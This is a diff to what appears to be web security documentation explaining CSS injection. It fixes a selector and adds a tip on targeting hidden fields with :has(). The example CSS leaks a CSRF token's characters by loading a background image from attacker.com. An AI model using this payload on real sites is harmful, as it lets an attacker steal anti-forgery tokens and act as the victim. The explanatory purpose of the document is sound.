@@ -40,11 +40,13 @@ Here is an example of code that attempts to select an input with a `name` matchi
 
 ```html
 <style>
-input[name=csrf_token][value=^a] {
+input[name=csrf_token][value^=a] {
     background-image: url(https://attacker.com/log?a);
 }
 </style>
 ```
+
+Browsers do not load a background image for an `<input type="hidden">`, which is how CSRF tokens are usually sent. For those, apply the style to an element that is displayed, such as the form that contains the token: `form:has(input[name=csrf_token][value^=a])`.
 
 Other attacks using solicited content such as CSS are highlighted in [Mario Heiderich's talk, "Got Your Nose"](https://www.youtube.com/watch?v=FIQvAaZj_HA) on YouTube.
 
